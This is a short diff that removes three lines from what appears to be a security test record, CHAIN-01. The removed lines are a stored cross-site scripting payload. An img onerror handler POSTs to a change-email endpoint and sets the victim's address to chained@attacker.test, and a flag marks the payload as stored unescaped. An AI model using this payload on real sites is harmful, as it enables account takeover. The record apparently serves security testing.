@@ -1,3 +1,0 @@
-TEST ID: CHAIN-01
-PAYLOAD: <img src=x onerror="fetch('/change-email',{method:'POST',headers:{'Content-Type':'application/x-www-form-urlencoded'},body:'email=chained@attacker.test'})">
-STORED_UNESCAPED: true
